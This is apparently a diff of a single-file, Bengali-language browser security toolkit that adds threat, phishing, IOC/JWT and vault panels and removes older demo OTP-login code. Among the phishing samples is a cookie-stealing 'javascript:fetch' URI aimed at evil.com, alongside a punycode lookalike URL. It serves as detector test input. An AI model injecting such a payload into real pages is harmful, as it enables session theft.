+            <button data-cs="py" class="sec px-2.5 py-1.5 rounded-lg">Python স্যাম্পল</button>
+            <button data-cs="js" class="sec px-2.5 py-1.5 rounded-lg">JS স্যাম্পল</button>
+            <button data-cs="html" class="sec px-2.5 py-1.5 rounded-lg">HTML স্যাম্পল</button>
           </div>
-          <div id="playbook-steps" class="space-y-2"></div>
         </div>
-      </section>
+        <div class="relative">
+          <textarea id="code-in" rows="8" placeholder="এখানে HTML, C, C++, Python বা JavaScript কোড পেস্ট করুন..." class="inp w-full rounded-xl p-3.5 pr-12 text-xs mono"></textarea>
+          <button data-clr="code-in" class="bad-btn px-2 py-1 rounded text-xs absolute top-2.5 right-2.5" title="ইনপুট কাটুন">✕</button>
+        </div>
+        <div class="flex flex-wrap gap-2 text-xs">
+          <button id="code-run" class="btn px-4 py-2 rounded-lg font-semibold">কোড স্ক্যান করুন</button>
+          <button id="code-res-clr" class="bad-btn px-3 py-2 rounded-lg">✕ ফলাফল কাটুন</button>
+        </div>
+      </div>
+      <div id="code-out" class="card rounded-2xl p-5 text-xs text-[var(--muted)]">ফলাফল এখানে দেখাবে।</div>
+    </section>
 
-      <!-- Site Page Panel -->
-      <section id="panel-site" class="hidden space-y-5 panel-anim">
-        <div class="card-surface rounded-2xl p-6 space-y-4 text-xs sm:text-sm">
-          <h2 class="text-lg font-bold">সাইট তথ্য ও আর্কিটেকচার নির্দেশিকা (v5.0)</h2>
-          <p class="text-[var(--muted-foreground)] leading-relaxed">
-            <strong>Shurokkha Shield Pro v5.0</strong> সিঙ্গেল-ফাইল `index.html` হিসেবে ব্রাউজারে চলে। হ্যাশ হিসাব (`crypto.subtle`), সিক্রেট স্ক্যান, নেটওয়ার্ক চেক, ইনসিডেন্ট প্লেবুক এবং সমন্বিত রিপোর্ট এক্সপোর্ট সবই লোকালি কাজ করে।
-          </p>
+    <!-- THREAT / MALWARE / ATTACK -->
+    <section id="panel-threat" class="hidden space-y-4">
+      <div class="card rounded-2xl p-5 space-y-3">
+        <div class="flex flex-wrap items-center justify-between gap-2">
+          <h2 class="text-lg font-bold">ম্যালওয়্যার, ভাইরাস, লগ ও অ্যাটাক ইঞ্জিন</h2>
+          <div class="flex flex-wrap gap-1.5 text-xs">
+            <button id="th-sample-mal" class="sec px-2.5 py-1.5 rounded-lg">Ransomware/RAT স্যাম্পল</button>
+            <button id="th-sample-b64" class="sec px-2.5 py-1.5 rounded-lg">Base64 পেলোড স্যাম্পল</button>
+            <button id="th-sample-log" class="sec px-2.5 py-1.5 rounded-lg">SSH/SQLi/Log4j লগ</button>
+          </div>
         </div>
-      </section>
-    </main>
-  </div>
+        <input id="th-file" type="file" class="text-xs text-[var(--muted)]" />
+        <div class="relative">
+          <textarea id="th-in" rows="7" placeholder="লগ, ভাইরাস/ম্যালওয়্যার নোট, Base64/Hex স্ট্রিং বা IOC পেস্ট করুন..." class="inp w-full rounded-xl p-3.5 pr-12 text-xs mono"></textarea>
+          <button data-clr="th-in" class="bad-btn px-2 py-1 rounded text-xs absolute top-2.5 right-2.5" title="ইনপুট কাটুন">✕</button>
+        </div>
+        <div class="flex flex-wrap gap-2 text-xs">
+          <button id="th-run" class="btn px-4 py-2 rounded-lg font-semibold">ডিপ থ্রেট স্ক্যান</button>
+          <button id="th-res-clr" class="bad-btn px-3 py-2 rounded-lg">✕ ফলাফল কাটুন</button>
+          <button id="th-csv" class="sec px-3 py-2 rounded-lg">Safe CSV</button>
+          <button id="th-ufw" class="sec px-3 py-2 rounded-lg">UFW ব্লক কপি</button>
+        </div>
+      </div>
+      <div id="th-out" class="card rounded-2xl p-5 text-xs text-[var(--muted)]">স্ক্যানের অপেক্ষায়।</div>
+
+      <div class="card rounded-2xl p-5 space-y-3">
+        <h3 class="text-sm font-bold">কাস্টম Safe Regex রুল</h3>
+        <div class="grid grid-cols-1 sm:grid-cols-2 gap-2">
+          <input id="rn" class="inp rounded-lg px-3 py-2 text-xs" placeholder="রুল নাম (যেমন: Cobalt Strike)" />
+          <input id="rp" class="inp rounded-lg px-3 py-2 text-xs mono" placeholder="প্যাটার্ন (যেমন: cobalt|beacon)" />
+        </div>
+        <div class="flex gap-2 text-xs">
+          <button id="r-add" class="sec px-3 py-1.5 rounded-lg">+ যোগ করুন</button>
+          <button id="r-clr" class="bad-btn px-3 py-1.5 rounded-lg">✕ কাস্টম রুল কাটুন</button>
+        </div>
+        <div id="r-list" class="flex flex-wrap gap-1.5 text-xs"></div>
+      </div>
+    </section>
+
+    <!-- PHISHING & AI -->
+    <section id="panel-phish" class="hidden space-y-4">
+      <div class="card rounded-2xl p-5 space-y-3">
+        <h2 class="text-lg font-bold">ফিশিং URL, OTP স্ক্যাম ও AI Intent</h2>
+        <div class="relative">
+          <input id="ph-in" class="inp w-full rounded-xl px-3.5 py-2.5 pr-12 text-xs mono" placeholder="https://... বা SMS/OTP মেসেজ বা মনের ভাব লিখুন..." />
+          <button data-clr="ph-in" class="bad-btn px-2 py-1 rounded text-xs absolute top-2 right-2">✕</button>
+        </div>
+        <div class="flex flex-wrap gap-2 text-xs">
+          <button id="ph-run" class="btn px-4 py-2 rounded-lg font-semibold">বিশ্লেষণ করুন</button>
+          <button id="ph-res-clr" class="bad-btn px-3 py-2 rounded-lg">✕ ফলাফল কাটুন</button>
+          <button data-ps="http://xn--bkash-verify.xyz/otp" class="sec px-2.5 py-1.5 rounded-lg">Punycode</button>
+          <button data-ps="javascript:fetch('https://evil.com?c='+document.cookie)" class="sec px-2.5 py-1.5 rounded-lg">JS URI</button>
+          <button data-ps="জরুরি! আপনার নগদ অ্যাকাউন্ট বন্ধ হবে, OTP দিন" class="sec px-2.5 py-1.5 rounded-lg">OTP স্ক্যাম</button>
+        </div>
+      </div>
+      <div id="ph-out" class="card rounded-2xl p-5 text-xs text-[var(--muted)]">ফলাফল নেই।</div>
+    </section>
+
+    <!-- IOC, JWT & HASH TOOLS -->
+    <section id="panel-tools" class="hidden space-y-4">
+      <div class="grid grid-cols-1 lg:grid-cols-2 gap-4">
+        <div class="card rounded-2xl p-5 space-y-3">
+          <h2 class="text-base font-bold">IOC & Entropy Extractor</h2>
+          <div class="relative">
+            <textarea id="ioc-in" rows="5" class="inp w-full rounded-xl p-3 pr-11 text-xs mono" placeholder="IP, Domain, Email, API Key বা লগ পেস্ট করুন..."></textarea>
+            <button data-clr="ioc-in" class="bad-btn px-2 py-1 rounded text-xs absolute top-2 right-2">✕</button>
+          </div>
+          <div class="flex gap-2 text-xs">
+            <button id="ioc-run" class="btn px-3.5 py-2 rounded-lg font-semibold">Extract IOC</button>
+            <button id="ioc-clr" class="bad-btn px-3 py-2 rounded-lg">✕ কাটুন</button>
+          </div>
+          <div id="ioc-out" class="sub rounded-xl p-3 text-xs mono"></div>
+        </div>
+
+        <div class="card rounded-2xl p-5 space-y-3">
+          <h2 class="text-base font-bold">JWT Decoder & SHA-256</h2>
+          <div class="relative">
+            <input id="jwt-in" class="inp w-full rounded-xl px-3 py-2 pr-11 text-xs mono" placeholder="JWT token (eyJ...) অথবা যেকোনো টেক্সট..." />
+            <button data-clr="jwt-in" class="bad-btn px-2 py-1 rounded text-xs absolute top-1.5 right-1.5">✕</button>
+          </div>
+          <div class="flex gap-2 text-xs">
+            <button id="jwt-run" class="btn px-3.5 py-2 rounded-lg font-semibold">Decode JWT</button>
+            <button id="sha-run" class="sec px-3.5 py-2 rounded-lg">SHA-256</button>
+            <button id="jwt-clr" class="bad-btn px-3 py-2 rounded-lg">✕ কাটুন</button>
+          </div>
+          <div id="jwt-out" class="sub rounded-xl p-3 text-xs mono"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- VAULT & QUIZ -->
+    <section id="panel-vault" class="hidden space-y-4">
+      <div class="grid grid-cols-1 lg:grid-cols-2 gap-4">
+        <div class="card rounded-2xl p-5 space-y-3">
+          <h2 class="text-base font-bold">AES-GCM Vault (20s Auto-Lock)</h2>
+          <input id="vm" type="password" class="inp w-full rounded-lg px-3 py-2 text-xs" placeholder="Master Passphrase" />
+          <div class="grid grid-cols-2 gap-2">
+            <input id="vs" class="inp rounded-lg px-3 py-2 text-xs" placeholder="Site / Account" />
+            <input id="vp" class="inp rounded-lg px-3 py-2 text-xs" placeholder="Secret / Password" />
+          </div>
+          <div class="flex flex-wrap gap-2 text-xs">
+            <button id="v-save" class="btn px-3 py-1.5 rounded-lg">Encrypt & Save</button>
+            <button id="v-open" class="sec px-3 py-1.5 rounded-lg">Decrypt</button>
+            <button id="v-clr" class="bad-btn px-3 py-1.5 rounded-lg">✕ কাটুন</button>
+            <button id="v-exp" class="sec px-3 py-1.5 rounded-lg">Backup JSON</button>
+          </div>
+          <div id="v-out" class="sub rounded-xl p-3 text-xs mono">লকড</div>
+        </div>
+
+        <div class="card rounded-2xl p-5 space-y-3">
+          <div class="flex justify-between items-center">
+            <h2 class="text-base font-bold">চেকলিস্ট ও কুইজ</h2>
+            <button id="chk-rst" class="bad-btn px-2.5 py-1 rounded text-xs">✕ রিসেট</button>
+          </div>
+          <div id="chk-box" class="grid grid-cols-1 sm:grid-cols-2 gap-1.5 text-xs"></div>
+          <div id="qz-box" class="space-y-2 text-xs pt-2 border-t border-[var(--border)]"></div>
+        </div>
+      </div>
+    </section>
+  </main>
 
   <script>
-  (() => {
-    const BN_DIGITS = ['০', '১', '২', '৩', '৪', '৫', '৬', '৭', '৮', '৯'];
-    let currentLang = 'bn';
-    let lastQuizSummary = null;
-    const copyRegistry = new Map();
-    let copySeq = 1;
+  (function(){
+    const $ = id => document.getElementById(id);
+    const esc = s => String(s??'').replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+    const K = { theme:'v9_theme', tab:'v9_tab', rules:'v9_rules', vault:'v9_vault', chk:'v9_chk' };
+    const rd = (k,d)=>{try{return JSON.parse(localStorage.getItem(k)||JSON.stringify(d))}catch{return d}};
+    const wr = (k,v)=>{try{localStorage.setItem(k,JSON.stringify(v))}catch{}};
+    const rxSafe = p=>{try{return new RegExp(p,'i')}catch{return null}};
+    const csvSafe = v=>{const s=String(v??'');return `"${(/^[=+\-@\t\r]/.test(s)?"'"+s:s).replace(/"/g,'""')}"`};
+    const dl = (name,mime,data)=>{const u=URL.createObjectURL(new Blob([data],{type:mime}));const a=document.createElement('a');a.href=u;a.download=name;a.click();setTimeout(()=>URL.revokeObjectURL(u),1500)};
+    let tt=null; const toast=m=>{const e=$('toast');e.textContent=m;e.classList.remove('hidden');clearTimeout(tt);tt=setTimeout(()=>e.classList.add('hidden'),2200)};
 
-    function registerCopy(text) {
-      const id = String(copySeq++);
-      copyRegistry.set(id, String(text ?? ''));
-      return id;
-    }
-
-    function toBn(val) {
-      const str = String(val);
-      if (currentLang === 'en') return str;
-      return str.replace(/\d/g, d => BN_DIGITS[Number(d)]);
-    }
-
-    function escapeHtml(str) {
-      return String(str ?? '')
-        .replace(/&/g, '&amp;')
-        .replace(/</g, '&lt;')
-        .replace(/>/g, '&gt;')
-        .replace(/"/g, '&quot;')
-        .replace(/'/g, '&#39;');
-    }
-
-    function csvSafe(val) {
-      const s = String(val ?? '');
-      const neutralized = /^[=+\-@\t\r]/.test(s) ? "'" + s : s;
-      return '"' + neutralized.replace(/"/g, '""') + '"';
-    }
-
-    let toastTimer = null;
-    function showToast(msg) {
-      const box = document.getElementById('toast-box');
-      box.textContent = msg;
-      box.classList.remove('hidden');
-      clearTimeout(toastTimer);
-      toastTimer = setTimeout(() => box.classList.add('hidden'), 2600);
-    }
-
-    function copyText(text, successMsg) {
-      const val = String(text ?? '');
-      if (!val) return;
-      if (navigator.clipboard && window.isSecureContext) {
-        navigator.clipboard.writeText(val).then(() => showToast(successMsg || 'কপি করা হয়েছে')).catch(() => fallbackCopy(val, successMsg));
-        return;
-      }
-      fallbackCopy(val, successMsg);
-    }
-
-    function fallbackCopy(text, successMsg) {
-      const ta = document.createElement('textarea');
-      ta.value = text;
-      ta.style.position = 'fixed';
-      ta.style.opacity = '0';
-      document.body.appendChild(ta);
-      ta.select();
-      try {
-        document.execCommand('copy');
-        showToast(successMsg || 'কপি করা হয়েছে');
-      } catch (e) {
-        showToast('কপি করা যায়নি');
-      }
-      document.body.removeChild(ta);
-    }
-
-    function triggerDownload(blob, filename) {
-      const url = URL.createObjectURL(blob);
-      const a = document.createElement('a');
-      a.href = url;
-      a.download = filename;
-      document.body.appendChild(a);
-      a.click();
-      document.body.removeChild(a);
-      setTimeout(() => URL.revokeObjectURL(url), 1000);
-    }
-
-    function storageGet(key, fallback) {
-      try {
-        const val = localStorage.getItem(key);
-        return val ? JSON.parse(val) : fallback;
-      } catch (e) {
-        return fallback;
-      }
-    }
-
-    function storageSet(key, value) {
-      try {
-        localStorage.setItem(key, JSON.stringify(value));
-      } catch (e) {}
-    }
-
-    function secureRandInt(max) {
-      if (max <= 0) return 0;
-      if (window.crypto && window.crypto.getRandomValues) {
-        const arr = new Uint32Array(1);
-        const limit = Math.floor(0x100000000 / max) * max;
-        let v;
-        do { window.crypto.getRandomValues(arr); v = arr[0]; } while (v >= limit);
-        return v % max;
-      }
-      return Math.floor(Math.random() * max);
-    }
-
-    // ---------- OTP & Account Management (Fixed) ----------
-    let otpMode = 'mobile';
-    let generatedOtp = '';
-    let otpExpiresAt = 0;
-    let otpResendUntil = 0;
-    let otpAttempts = 0;
-
-    function formatMmSs(ms) {
-      const sec = Math.max(0, Math.ceil(ms / 1000));
-      const m = String(Math.floor(sec / 60)).padStart(2, '0');
-      const s = String(sec % 60).padStart(2, '0');
-      return `${m}:${s}`;
-    }
-
-    function updateOtpTimerUI() {
-      const sendBtn = document.getElementById('send-otp-btn');
-      const resendBtn = document.getElementById('resend-otp-btn');
-      const ttlEl = document.getElementById('otp-ttl-text');
-      const attEl = document.getElementById('otp-attempts-text');
-      attEl.textContent = toBn(otpAttempts);
-
-      const now = Date.now();
-      const remTtl = otpExpiresAt - now;
-      const remCooldown = Math.ceil((otpResendUntil - now) / 1000);
-
-      if (otpExpiresAt > 0) {
-        ttlEl.textContent = remTtl > 0 ? formatMmSs(remTtl) : 'মেয়াদ শেষ';
-      }
-      if (remCooldown > 0) {
-        sendBtn.disabled = true;
-        sendBtn.textContent = `${remCooldown}s`;
-        resendBtn.disabled = true;
-        resendBtn.classList.add('opacity-60');
-        resendBtn.textContent = `Resend (${remCooldown}s)`;
-      } else {
-        sendBtn.disabled = false;
-        sendBtn.textContent = 'OTP পাঠান';
-        resendBtn.disabled = false;
-        resendBtn.classList.remove('opacity-60');
-        resendBtn.textContent = 'Resend';
-      }
-    }
-
-    setInterval(updateOtpTimerUI, 1000);
-
-    function triggerOtpSend() {
-      const target = document.getElementById('otp-target-input').value.trim();
-      const errEl = document.getElementById('auth-error');
-      if (otpMode === 'mobile' && !/^\+?\d{8,15}$/.test(target.replace(/[\s-]/g, ''))) {
-        errEl.textContent = 'সঠিক মোবাইল নম্বর দিন (কমপক্ষে ৮ ডিজিট)।';
-        errEl.classList.remove('hidden');
-        return;
-      }
-      if (otpMode === 'email' && !/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(target)) {
-        errEl.textContent = 'সঠিক ইমেইল ঠিকানা দিন।';
-        errEl.classList.remove('hidden');
-        return;
-      }
-
-      errEl.classList.add('hidden');
-      generatedOtp = String(100000 + secureRandInt(900000));
-      otpExpiresAt = Date.now() + 3 * 60 * 1000;
-      otpResendUntil = Date.now() + 30 * 1000;
-      otpAttempts = 0;
-
-      document.getElementById('otp-demo-code').textContent = generatedOtp;
-      document.getElementById('otp-demo-banner').classList.remove('hidden');
-      document.getElementById('otp-verify-row').classList.remove('hidden');
-      document.getElementById('otp-status-row').classList.remove('hidden');
-      updateOtpTimerUI();
-      showToast(otpMode === 'mobile' ? `মোবাইলে OTP পাঠানো হয়েছে (${target})` : `ইমেইলে OTP পাঠানো হয়েছে (${target})`);
-    }
-
-    function setOtpMode(mode) {
-      otpMode = mode;
-      const isLocal = mode === 'local';
-      document.getElementById('otp-auth-box').classList.toggle('hidden', isLocal);
-      document.getElementById('auth-form').classList.toggle('hidden', !isLocal);
-      document.getElementById('auth-error').classList.add('hidden');
-
-      document.getElementById('otp-tab-mobile').className = mode === 'mobile' ? 'btn-primary rounded-lg py-2 px-2 font-semibold' : 'btn-secondary rounded-lg py-2 px-2 font-semibold';
-      document.getElementById('otp-tab-email').className = mode === 'email' ? 'btn-primary rounded-lg py-2 px-2 font-semibold' : 'btn-secondary rounded-lg py-2 px-2 font-semibold';
-      document.getElementById('otp-tab-local').className = mode === 'local' ? 'btn-primary rounded-lg py-2 px-2 font-semibold' : 'btn-secondary rounded-lg py-2 px-2 font-semibold';
-
-      const lbl = document.getElementById('otp-target-label');
-      const inp = document.getElementById('otp-target-input');
-      if (mode === 'mobile') {
-        lbl.textContent = 'মোবাইল নম্বর (যেমন: 01712345678)';
-        inp.placeholder = '01712345678';
-      } else if (mode === 'email') {
-        lbl.textContent = 'ইমেইল ঠিকানা (যেমন: name@example.com)';
-        inp.placeholder = 'name@example.com';
-      }
-    }
-
-    document.getElementById('otp-tab-mobile').addEventListener('click', () => setOtpMode('mobile'));
-    document.getElementById('otp-tab-email').addEventListener('click', () => setOtpMode('email'));
-    document.getElementById('otp-tab-local').addEventListener('click', () => setOtpMode('local'));
-    document.getElementById('send-otp-btn').addEventListener('click', triggerOtpSend);
-    document.getElementById('resend-otp-btn').addEventListener('click', triggerOtpSend);
-
-    document.getElementById('fill-demo-otp-btn').addEventListener('click', () => {
-      if (generatedOtp) document.getElementById('otp-code-input').value = generatedOtp;
-    });
-
-    document.getElementById('verify-otp-btn').addEventListener('click', () => {
-      const target = document.getElementById('otp-target-input').value.trim();
-      const code = document.getElementById('otp-code-input').value.trim();
-      const errEl = document.getElementById('auth-error');
-
-      if (!target) {
-        errEl.textContent = 'মোবাইল নম্বর বা ইমেইল দিন।';
-        errEl.classList.remove('hidden');
-        return;
-      }
-      if (!generatedOtp || Date.now() > otpExpiresAt) {
-        errEl.textContent = 'OTP-এর মেয়াদ শেষ হয়ে গেছে। নতুন OTP পাঠান।';
-        errEl.classList.remove('hidden');
-        return;
-      }
-      if (otpAttempts >= 5) {
-        errEl.textContent = 'ভুল চেষ্টার সীমা (৫ বার) শেষ। নতুন OTP পাঠান।';
-        errEl.classList.remove('hidden');
-        return;
-      }
-      if (code !== generatedOtp) {
-        otpAttempts++;
-        updateOtpTimerUI();
-        errEl.textContent = `ভুল OTP কোড! বাকি চেষ্টা: ${toBn(Math.max(0, 5 - otpAttempts))} বার।`;
-        errEl.classList.remove('hidden');
-        return;
-      }
-
-      generatedOtp = '';
-      document.getElementById('otp-code-input').value = '';
-      errEl.classList.add('hidden');
-      const provider = otpMode === 'mobile' ? 'Mobile OTP' : 'Email OTP';
-      storageSet('shurokkha_account', { username: target, provider });
-      refreshSavedAccountUI();
-      enterApp(target, provider);
-      showToast(`${provider} যাচাই সম্পন্ন হয়েছে`);
-    });
-
-    const authGate = document.getElementById('auth-gate');
-    const appShell = document.getElementById('app-shell');
-
-    function refreshSavedAccountUI() {
-      const acc = storageGet('shurokkha_account', null);
-      const box = document.getElementById('saved-account-box');
-      if (acc && typeof acc.username === 'string' && acc.username.trim()) {
-        box.classList.remove('hidden');
-        document.getElementById('saved-acc-user').textContent = `${acc.username}${acc.provider ? ' (' + acc.provider + ')' : ''}`;
-      } else {
-        box.classList.add('hidden');
-      }
-    }
-
-    function enterApp(username, provider = '') {
-      const cleanUser = String(username || '').trim();
-      if (!cleanUser) return;
-      const cleanProv = String(provider || 'Local').trim();
-      storageSet('shurokkha_session', { active: true, username: cleanUser, provider: cleanProv, at: Date.now() });
-      document.getElementById('active-user-badge').textContent = cleanUser;
-      document.getElementById('user-menu-meta').textContent = `${cleanUser} · ${cleanProv}`;
-      authGate.classList.add('hidden');
-      appShell.classList.remove('hidden');
-      updateDashboardSummary();
-    }
-
-    document.getElementById('provider-google-btn').addEventListener('click', () => {
-      const user = 'user.google@local';
-      storageSet('shurokkha_account', { username: user, provider: 'Google' });
-      refreshSavedAccountUI();
-      enterApp(user, 'Google');
-    });
-
-    document.getElementById('provider-fb-btn').addEventListener('click', () => {
-      const user = 'user.facebook@local';
-      storageSet('shurokkha_account', { username: user, provider: 'Facebook' });
-      refreshSavedAccountUI();
-      enterApp(user, 'Facebook');
-    });
-
-    document.getElementById('auth-form').addEventListener('submit', e => {
-      e.preventDefault();
-      const username = document.getElementById('auth-name').value.trim();
-      const pin = document.getElementById('auth-pin').value;
-      const errEl = document.getElementById('auth-error');
-      if (!username || pin.length < 4) {
-        errEl.textContent = 'সঠিক নাম এবং অন্তত ৪ অক্ষরের পিন দিন।';
-        errEl.classList.remove('hidden');
-        return;
-      }
-      errEl.classList.add('hidden');
-      storageSet('shurokkha_account', { username, pin, provider: 'Local PIN' });
-      document.getElementById('auth-pin').value = '';
-      refreshSavedAccountUI();
-      enterApp(username, 'Local PIN');
-      showToast('লোকাল অ্যাকাউন্টে প্রবেশ সম্পন্ন হয়েছে');
-    });
-
-    document.getElementById('quick-login-btn').addEventListener('click', () => {
-      const acc = storageGet('shurokkha_account', null);
-      if (acc && acc.username) enterApp(acc.username, acc.provider || 'Local');
-    });
-
-    document.getElementById('clear-acc-btn').addEventListener('click', () => {
-      localStorage.removeItem('shurokkha_account');
-      localStorage.removeItem('shurokkha_session');
-      refreshSavedAccountUI();
-      showToast('সংরক্ষিত প্রোফাইল মুছে ফেলা হয়েছে');
-    });
-
-    const userMenuBtn = document.getElementById('user-menu-btn');
-    const userMenuDropdown = document.getElementById('user-menu-dropdown');
-    userMenuBtn.addEventListener('click', e => {
-      e.stopPropagation();
-      userMenuDropdown.classList.toggle('hidden');
-    });
-    document.addEventListener('click', () => userMenuDropdown.classList.add('hidden'));
-    userMenuDropdown.addEventListener('click', e => e.stopPropagation());
-
-    document.getElementById('menu-go-home').addEventListener('click', () => { userMenuDropdown.classList.add('hidden'); switchTab('home'); });
-    document.getElementById('menu-go-agent').addEventListener('click', () => { userMenuDropdown.classList.add('hidden'); switchTab('agent'); });
-    document.getElementById('menu-go-playbook').addEventListener('click', () => {
-      userMenuDropdown.classList.add('hidden');
-      switchTab('awareness');
-      setTimeout(() => document.getElementById('playbook-card').scrollIntoView({ behavior: 'smooth' }), 80);
-    });
-    document.getElementById('menu-go-site').addEventListener('click', () => { userMenuDropdown.classList.add('hidden'); switchTab('site'); });
-    document.getElementById('logout-btn').addEventListener('click', () => {
-      userMenuDropdown.classList.add('hidden');
-      stopQrCamera();
-      localStorage.removeItem('shurokkha_session');
-      appShell.classList.add('hidden');
-      authGate.classList.remove('hidden');
-      refreshSavedAccountUI();
-      showToast('লগআউট সম্পন্ন হয়েছে');
-    });
-
-    // ---------- Dashboard, Backup & Combined Incident Report ----------
-    function updateDashboardSummary() {
-      const maxScore = phishHistory.length > 0 ? Math.max(...phishHistory.map(x => Number(x.score) || 0)) : 0;
-      document.getElementById('ov-phish-count').textContent = toBn(phishHistory.length);
-      document.getElementById('ov-phish-max').textContent = toBn(maxScore);
-      document.getElementById('ov-log-threats').textContent = toBn(lastLogEvents.length);
-      document.getElementById('ov-log-ips').textContent = toBn(lastLogIps.length);
-      document.getElementById('ov-quiz-score').textContent = lastQuizSummary ? `${toBn(lastQuizSummary.score)}/${toBn(lastQuizSummary.total)}` : '—';
-      document.getElementById('ov-checklist-total').textContent = toBn(checklistData.length);
-
-      const statusBadge = document.getElementById('ov-status-badge');
-      const highThreat = maxScore >= 55 || lastLogEvents.some(e => e.sev === 'critical');
-      const warnThreat = !highThreat && (maxScore >= 22 || lastLogEvents.length > 0);
-      if (highThreat) {
-        statusBadge.className = 'inline-block badge-danger px-2.5 py-0.5 rounded-full text-xs font-semibold mt-2';
-        statusBadge.textContent = currentLang === 'en' ? 'High Alert' : 'উচ্চ সতর্কতা';
-      } else if (warnThreat) {
-        statusBadge.className = 'inline-block badge-warn px-2.5 py-0.5 rounded-full text-xs font-semibold mt-2';
-        statusBadge.textContent = currentLang === 'en' ? 'Caution' : 'সতর্কতা';
-      } else {
-        statusBadge.className = 'inline-block badge-safe px-2.5 py-0.5 rounded-full text-xs font-semibold mt-2';
-        statusBadge.textContent = currentLang === 'en' ? 'Normal' : 'স্বাভাবিক';
-      }
-    }
-
-    document.getElementById('backup-export-btn').addEventListener('click', () => {
-      const payload = {
-        version: '5.0',
-        exportedAt: new Date().toISOString(),
-        lang: currentLang,
-        theme: document.documentElement.getAttribute('data-theme') || 'dark',
-        checklist: checkedState,
-        phishHistory,
-        qrHistory,
-        tickets: supportTickets
-      };
-      triggerDownload(new Blob([JSON.stringify(payload, null, 2)], { type: 'application/json' }), 'shurokkha-v50-backup.json');
-      showToast('ব্যাকআপ JSON ডাউনলোড হয়েছে');
-    });
-
-    document.getElementById('full-report-export-btn').addEventListener('click', () => {
-      const session = storageGet('shurokkha_session', {});
-      const report = {
-        suite: 'Shurokkha Shield Pro v5.0',
-        generatedAt: new Date().toISOString(),
-        user: session.username || 'Guest',
-        phishingAndQrScans: phishHistory,
-        logEvents: lastLogEvents,
-        flaggedIps: lastLogIps,
-        codeFindings: lastCodeFindings,
-        tickets: supportTickets
-      };
-      triggerDownload(new Blob([JSON.stringify(report, null, 2)], { type: 'application/json' }), 'shurokkha-v50-incident-report.json');
-      showToast('সমন্বিত ইনসিডেন্ট রিপোর্ট ডাউনলোড হয়েছে');
-    });
-
-    document.getElementById('backup-import-input').addEventListener('change', e => {
-      const file = e.target.files && e.target.files[0];
-      if (!file) return;
-      const reader = new FileReader();
-      reader.onload = ev => {
-        try {
-          const data = JSON.parse(String(ev.target.result || '{}'));
-          if (data.checklist && typeof data.checklist === 'object') {
-            checkedState = data.checklist;
-            storageSet('shurokkha_checklist_v1', checkedState);
-          }
-          if (Array.isArray(data.phishHistory)) {
-            phishHistory = data.phishHistory.slice(0, 6);
-            storageSet('shurokkha_phish_history', phishHistory);
-          }
-          if (Array.isArray(data.qrHistory)) {
-            qrHistory = data.qrHistory.slice(0, 6);
-            storageSet('shurokkha_qr_history', qrHistory);
-            renderQrHistory();
-          }
-          if (Array.isArray(data.tickets)) {
-            supportTickets = data.tickets;
-            storageSet('shurokkha_tickets', supportTickets);
-            renderTickets();
-          }
-          if (data.theme) applyTheme(data.theme);
-          if (data.lang) applyLanguage(data.lang, false);
-          renderChecklist();
-          renderPhishHistory();
-          updateDashboardSummary();
-          showToast('ব্যাকআপ রিস্টোর হয়েছে');
-        } catch (err) {
-          showToast('সঠিক JSON ফাইল দিন');
-        }
-      };
-      reader.readAsText(file);
-      e.target.value = '';
-    });
-
-    // ---------- Language & Theme ----------
-    const i18n = {
-      bn: {
-        authTitle: 'সুরক্ষা শিল্ড প্রো — OTP ও অ্যাকাউন্ট প্রবেশ',
-        authDesc: 'মোবাইল বা ইমেইলে ৬-সংখ্যার OTP পাঠিয়ে প্রবেশ করুন (মেয়াদ ৩ মিনিট, রিসেন্ড কুলডাউন ৩০ সেকেন্ড, সর্বোচ্চ ৫ বার চেষ্টা)।',
-        nameLabel: 'ব্যবহারকারীর নাম / ইমেইল',
-        pinLabel: 'পিন / পাসকোড (কমপক্ষে ৪ অক্ষর)',
-        authSubmit: 'অ্যাকাউন্ট তৈরি / প্রবেশ করুন',
-        savedLabel: 'সংরক্ষিত প্রোফাইল:',
-        quickLogin: 'দ্রুত প্রবেশ',
-        clearAcc: 'মুছুন',
-        scoreLabel: 'সতর্কতা স্কোর:',
-        logout: 'লগআউট / OTP পরিবর্তন',
-        tabs: {
-          home: 'হোমপেজ',
-          overview: 'ওভারভিউ',
-          phishing: 'ফিশিং ও লিংক',
-          qr: 'ক্যামেরা QR',
-          logs: 'লগ ও ফায়ারওয়াল',
-          guard: 'কোড, হ্যাশ ও সিক্রেট',
-          intel: 'IOC, JWT ও নেটওয়ার্ক',
-          agent: 'AI এজেন্ট ও অভিযোগ',
-          awareness: 'চেকলিস্ট, কুইজ ও প্লেবুক',
-          site: 'সাইট পেজ'
-        },
-        ovHeading: 'ব্যক্তিগত ও সার্ভার সাইবার সুরক্ষা ড্যাশবোর্ড',
-        ovSub: 'সব বিশ্লেষণ, হিস্ট্রি ও সেটিংস ব্রাউজারের localStorage-এ সংরক্ষিত থাকে। নিচ থেকে JSON ব্যাকআপ বা সমন্বিত ইনসিডেন্ট রিপোর্ট এক্সপোর্ট করতে পারেন।',
-        ovClLabel: 'চেকলিস্ট সম্পন্ন',
-        ovDonePrefix: 'সম্পন্ন ধাপ:',
-        openBtn: 'খুলুন →',
-        langToast: 'ভাষা বাংলায় সেট করা হয়েছে'
-      },
-      en: {
-        authTitle: 'Shurokkha Shield Pro v5.0 — OTP & Access',
-        authDesc: 'Sign in with a 6-digit Mobile or Email OTP (3-min TTL, 30s resend cooldown, max 5 attempts).',
-        nameLabel: 'Username / Email',
-        pinLabel: 'PIN / Passcode (min 4 characters)',
-        authSubmit: 'Create / Enter Account',
-        savedLabel: 'Saved Profile:',
-        quickLogin: 'Quick Enter',
-        clearAcc: 'Remove',
-        scoreLabel: 'Readiness Score:',
-        logout: 'Sign Out / Switch OTP',
-        tabs: {
-          home: 'Home',
-          overview: 'Overview',
-          phishing: 'Phishing & Links',
-          qr: 'Camera QR',
-          logs: 'Logs & Firewall',
-          guard: 'Code, Hash & Secrets',
-          intel: 'IOC, JWT & Network',
-          agent: 'AI Agent & Tickets',
-          awareness: 'Checklist, Quiz & Playbook',
-          site: 'Site Page'
-        },
-        ovHeading: 'Personal & Server Cyber Defense Dashboard',
-        ovSub: 'All scans, history, and settings stay in browser localStorage. Export a backup or combined incident report below.',
-        ovClLabel: 'Checklist Complete',
-        ovDonePrefix: 'Completed:',
-        openBtn: 'Open →',
